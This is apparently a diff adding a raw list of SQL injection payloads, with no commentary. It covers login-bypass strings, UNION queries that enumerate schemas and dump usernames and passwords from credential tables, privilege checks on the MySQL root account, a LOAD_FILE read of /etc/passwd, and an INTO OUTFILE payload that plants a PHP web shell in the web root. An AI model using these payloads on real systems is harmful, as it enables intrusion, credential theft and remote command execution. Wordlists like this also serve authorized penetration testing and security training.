@@ -1,0 +1,135 @@
+' OR '1'='1
+1' AND '1'='1
+admin' or '1'='1
+admin')-- -
+' OR 1=1--
+1' OR '1'='1'--
+') OR ('1'='1
+' OR 1=1#
+1 OR 1=1
+' order by 1-- -
+' order by 2-- -
+' order by 3-- -
+SELECT * FROM logins WHERE username LIKE 'admin%'
+' UNION select 1,2,3-- -
+' UNION select 1,@@version,3,4-- -
+UNION select username, 2, 3, 4 from passwords-- -
+SELECT SLEEP(5)
+' UNION select 1,database(),2,3-- -
+' UNION select 1,schema_name,3,4 from INFORMATION_SCHEMA.SCHEMATA-- -
+' UNION select 1,TABLE_NAME,TABLE_SCHEMA,4 from INFORMATION_SCHEMA.TABLES where table_schema='dev'-- -
+' UNION select 1,COLUMN_NAME,TABLE_NAME,TABLE_SCHEMA from INFORMATION_SCHEMA.COLUMNS where table_name='credentials'-- -
+' UNION select 1, username, password, 4 from dev.credentials-- -
+' UNION SELECT 1, user(), 3, 4-- -
+' UNION SELECT 1, super_priv, 3, 4 FROM mysql.user WHERE user="root"-- -
+' UNION SELECT 1, grantee, privilege_type, is_grantable FROM information_schema.user_privileges WHERE user="root"-- -
+' UNION SELECT 1, variable_name, variable_value, 4 FROM information_schema.global_variables where variable_name="secure_file_priv"-- -
+' UNION SELECT 1, LOAD_FILE("/etc/passwd"), 3, 4-- -
+select 'file written successfully!' into outfile '/var/www/html/proof.txt'
+' union select "",'<?php system($_REQUEST[0]); ?>', "", "" into outfile '/var/www/html/shell.php'-- -
+admin'--
+WHERE grantee="'root'@'localhost'"
+SELECT * FROM logins WHERE username='admin'-- ' AND password = 'something';
+UNION SELECT username, 2, 3, 4 from passwords-- '
+SELECT * from products where product_id = '1' UNION SELECT username, 2 from passwords
+' UNION select 1,TABLE_NAME,TABLE_SCHEMA,4 from INFORMATION_SCHEMA.TABLES where table_schema='ilfreight'-- -
+' UNION select 1,COLUMN_NAME,TABLE_NAME,TABLE_SCHEMA from INFORMATION_SCHEMA.COLUMNS where table_name='users'-- -
+' UNION select 1, username, password, 4 from ilfreight.users-- -
+' UNION SELECT 1, grantee, privilege_type, is_grantable FROM information_schema.user_privileges WHERE grantee="'root'@'localhost'"-- -
+'-'
+' or ''-'
+' or '' '
+' or ''&'
+' or ''^'
+' or ''*'
+" or ""-"
+" or "" "
+" or ""&"
+" or ""^"
+" or ""*"
+or true--
+" or true--
+' or true--
+") or true--
+') or true--
+' or 'x'='x
+') or ('x')=('x
+')) or (('x'))=(('x
+" or "x"="x
+") or ("x")=("x
+")) or (("x"))=(("x
+or 1=1
+or 1=1--
+or 1=1#
+or 1=1/*
+admin' --
+admin' #
+admin'/*
+admin' or '1'='1'--
+admin' or '1'='1'#
+admin' or '1'='1'/*
+admin'or 1=1 or ''='
+admin' or 1=1
+admin' or 1=1--
+admin' or 1=1#
+admin' or 1=1/*
+admin') or ('1'='1
+admin') or ('1'='1'--
+admin') or ('1'='1'#
+admin') or ('1'='1'/*
+admin') or '1'='1
+admin') or '1'='1'--
+admin') or '1'='1'#
+admin') or '1'='1'/*
+!1234 ' AND 1=0 UNION ALL SELECT 'admin', '81dc9bdb52d04dc20036dbd8313ed055
+admin" --
+admin" #
+admin"/*
+admin" or "1"="1
+admin" or "1"="1"--
+admin" or "1"="1"#
+admin" or "1"="1"/*
+admin"or 1=1 or ""="
+admin" or 1=1
+admin" or 1=1--
+admin" or 1=1#
+admin" or 1=1/*
+admin") or ("1"="1
+admin") or ("1"="1"--
+admin") or ("1"="1"#
+admin") or ("1"="1"/*
+admin") or "1"="1
+admin") or "1"="1"--
+admin") or "1"="1"#
+admin") or "1"="1"/*
+!1234 " AND 1=0 UNION ALL SELECT "admin", "81dc9bdb52d04dc20036dbd8313ed055
+" or 1=1
+" or 1=1#
+" or 1=1--
+" or 1=1/*
+' or 1=1
+' or 1=1#
+' or 1=1--
+' or 1=1/*
+!1234 " AND 1=0 UNION ALL SELECT "root", "81dc9bdb52d04dc20036dbd8313ed055
+!1234 ' AND 1=0 UNION ALL SELECT 'root', '81dc9bdb52d04dc20036dbd8313ed055
+root" #
+root" --
+root" or "1"="1
+root" or "1"="1"#
+root" or "1"="1"--
+root" or "1"="1"/*
+root" or 1=1
+root" or 1=1 or ""="
+root" or 1=1#
+root" or 1=1--
+root" or 1=1/*
+root") or "1"="1
+root") or "1"="1"#
+root") or "1"="1"--
+root") or "1"="1"/*
+root") or ("1"="1
+root") or ("1"="1"#
+root") or ("1"="1"--
+root") or ("1"="1"/*
+root"/*
